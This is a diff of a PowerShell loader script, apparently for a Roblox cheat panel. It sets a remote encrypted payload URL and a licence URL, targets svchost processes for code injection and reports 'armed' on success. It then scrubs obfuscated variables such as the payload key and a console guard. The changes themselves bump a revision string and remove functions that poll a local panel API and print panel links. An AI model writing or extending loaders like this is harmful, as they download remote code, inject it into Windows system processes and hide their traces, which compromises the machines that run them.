@@ -4,7 +4,7 @@ $LocalPayload = ''
 $PayloadUrl = 'https://v8kg.github.io/kurkuri-panel/payload.enc'
 $LicUrl = 'https://v8kg.github.io/kurkuri-panel/lic.json'
 $Key = ''
-$LoaderRev = 'kurkuri-rev-20261229-125654'
+$LoaderRev = 'kurkuri-rev-20261229-222852'
 $WatchSecs = 300
 for ($ai = 0; $ai -lt $args.Count; $ai++) {
     $tok = [string]$args[$ai]
@@ -1211,57 +1211,6 @@ function Get-SvchostTargets {
     return $list
 }
 
-function Convert-HexStr([string]$h) {
-    if (-not $h -or ($h.Length % 2) -ne 0 -or $h -notmatch '^[0-9a-fA-F]+$') { return $h }
-    $sb = New-Object System.Text.StringBuilder
-    for ($i = 0; $i -lt $h.Length; $i += 2) {
-        [void]$sb.Append([char][Convert]::ToInt32($h.Substring($i, 2), 16))
-    }
-    return $sb.ToString()
-}
-
-function Get-LivePanelInfo {
-    param([int]$WaitMs = 25000, [int]$PublicWaitMs = 35000)
-    $info = [pscustomobject]@{ Port = 0; Local = ''; Public = '' }
-    $sw = [Diagnostics.Stopwatch]::StartNew()
-    $state = $null
-    while ($sw.ElapsedMilliseconds -lt $WaitMs) {
-        foreach ($p in 8787..8836) {
-            try {
-                $resp = Invoke-WebRequest -Uri ("http://127.0.0.1:{0}/api/state" -f $p) -UseBasicParsing -TimeoutSec 1
-                if ($resp.StatusCode -eq 200) {
-                    $j = $resp.Content | ConvertFrom-Json
-                    if ($j -and [int]$j.port -gt 0) {
-                        $state = $j
-                        $info.Port = [int]$j.port
-                        $info.Local = Convert-HexStr ([string]$j.url)
-                        $info.Public = [string]$j.publicUrl
-                        break
-                    }
-                }
-            } catch { }
-        }
-        if ($state) { break }
-        Start-Sleep -Milliseconds 200
-    }
-    if (-not $info.Local -and $info.Port -gt 0) { $info.Local = "http://127.0.0.1:$($info.Port)/" }
-    $deadline = $WaitMs + $PublicWaitMs
-    while ($info.Port -gt 0 -and -not $info.Public -and $sw.ElapsedMilliseconds -lt $deadline) {
-        Start-Sleep -Milliseconds 400
-        try {
-            $resp = Invoke-WebRequest -Uri ("http://127.0.0.1:{0}/api/state" -f $info.Port) -UseBasicParsing -TimeoutSec 1
-            if ($resp.StatusCode -eq 200) {
-                $j = $resp.Content | ConvertFrom-Json
-                if ($j) {
-                    if ($j.url) { $info.Local = Convert-HexStr ([string]$j.url) }
-                    if ($j.publicUrl) { $info.Public = [string]$j.publicUrl; break }
-                }
-            }
-        } catch { }
-    }
-    return $info
-}
-
 function Stop-ExistingHost {
     $targets = @(Get-SvchostTargets)
     $had = $false
@@ -1489,18 +1438,8 @@ function Main-Launcher {
         Fail 'injection failed'
         return
     }
-    $links = $null
-    try { $links = Get-LivePanelInfo } catch { $links = $null }
     Clear-LauncherConsole
     Write-Host ((Paint '  [+] ' '7FA9EE') + (Paint 'armed' 'C2CEE6'))
-    if ($links -and $links.Local) {
-        Write-Host ((Paint '  panel  ' '628FDB') + (Paint $links.Local 'C2CEE6'))
-    }
-    if ($links -and $links.Public) {
-        Write-Host ((Paint '  public ' '628FDB') + (Paint $links.Public 'F06890'))
-    } elseif ($links -and $links.Port -gt 0) {
-        Write-Host ((Paint '  public ' '628FDB') + (Paint 'starting, check the panel header in a few seconds' '7186B3'))
-    }
     Write-Host ((Paint '  overlay ' '628FDB') + (Paint 'F8' 'C2CEE6') + (Paint '   open roblox whenever' '7186B3'))
     try {
         foreach ($dv in @('ScrubWords', 'ScrubLinePattern', 'PayloadKeyObf', 'ConsoleGuardB64', 'PayloadUrl', 'LicUrl', 'LocalFallback', 'ShimSource', 'ShimLoaded', 'LoaderRev', 'WatchSecs', 'LocalPayload')) {
